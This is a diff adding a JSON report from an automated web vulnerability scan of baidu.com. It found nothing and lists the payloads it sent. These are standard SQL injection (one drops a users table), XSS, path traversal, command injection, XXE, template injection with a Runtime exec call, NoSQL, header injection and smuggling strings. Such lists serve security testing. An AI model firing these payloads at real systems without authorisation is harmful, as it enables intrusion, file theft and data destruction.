@@ -1,0 +1,109 @@
+{
+  "scan_time": "2026-07-24T20:08:50.692118",
+  "domain": "baidu.com",
+  "error_responses": [],
+  "detected_vulnerabilities": [],
+  "auth_scan": {},
+  "admin_panels": [],
+  "database_services": [],
+  "reverse_probe": {},
+  "payloads_used": {
+    "sqli": [
+      "'",
+      "\"",
+      "'; DROP TABLE users--",
+      "' UNION SELECT NULL--",
+      "1/0",
+      "'||'",
+      "' AND 1=1--",
+      "' AND 1=2--",
+      "' OR '1'='1",
+      "' OR 1=1#",
+      "1' AND sleep(5)--",
+      "1; WAITFOR DELAY '0:0:5'--",
+      "' AND (SELECT COUNT(*) FROM users)>0--"
+    ],
+    "xss": [
+      "<script>alert(1)</script>",
+      "<img src=x onerror=alert(1)>",
+      "javascript:alert(1)",
+      "'\"><script>alert(1)</script>",
+      "<svg onload=alert(1)>",
+      "<body onload=alert(1)>",
+      "'><img src=x onerror=alert(1)>",
+      "\"<script>alert(1)</script>"
+    ],
+    "path_traversal": [
+      "../../../etc/passwd",
+      "..\\..\\..\\windows\\win.ini",
+      "....//....//etc/passwd",
+      "/etc/passwd",
+      "..%252f..%252f..%252fetc/passwd",
+      "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd",
+      "....\\....\\....\\windows\\win.ini"
+    ],
+    "command_injection": [
+      ";id",
+      "|whoami",
+      "&&dir",
+      "`cat /etc/passwd`",
+      "$(whoami)",
+      "; sleep 5",
+      "| ping -c 5 127.0.0.1",
+      "& whoami &",
+      "a;id",
+      "a|id",
+      "a&&id",
+      "a||id"
+    ],
+    "xxe": [
+      "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><foo>&xxe;</foo>",
+      "<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY test SYSTEM \"file:///etc/passwd\">]><root>&test;</root>"
+    ],
+    "ssi": [
+      "<!--#exec cmd=\"id\"-->",
+      "<!--#include file=\"/etc/passwd\"-->",
+      "<!--#echo var=\"DOCUMENT_ROOT\"-->"
+    ],
+    "template_injection": [
+      "{{7*7}}",
+      "${7*7}",
+      "<%= 7*7 %>",
+      "#{7*7}",
+      "${{7*7}}",
+      "{{config}}",
+      "{{self}}",
+      "{{7*'7'}}",
+      "${T(java.lang.Runtime).getRuntime().exec('id')}"
+    ],
+    "ldap_injection": [
+      "*)(uid=*))(|(uid=*",
+      "*()|&*",
+      "admin)(&)",
+      "*))(|(uid=*)"
+    ],
+    "xpath_injection": [
+      "' or '1'='1",
+      "' or ''='",
+      "1 or 1=1",
+      "' or 'a'='a",
+      "') or ('1'='1"
+    ],
+    "no_sql": [
+      "{$ne: null}",
+      "{$gt: ''}",
+      "' || '1'=='1",
+      "{\"$ne\": null}",
+      "{\"$gt\": \"\"}"
+    ],
+    "header_injection": [
+      "%0d%0aX-Injected: test",
+      "\r\nX-Injected: test",
+      "%0aX-Injected: test",
+      "%0dX-Injected: test"
+    ],
+    "smuggling": [
+      "Content-Length: 0\r\n\r\nGET /admin HTTP/1.1"
+    ]
+  }
+}
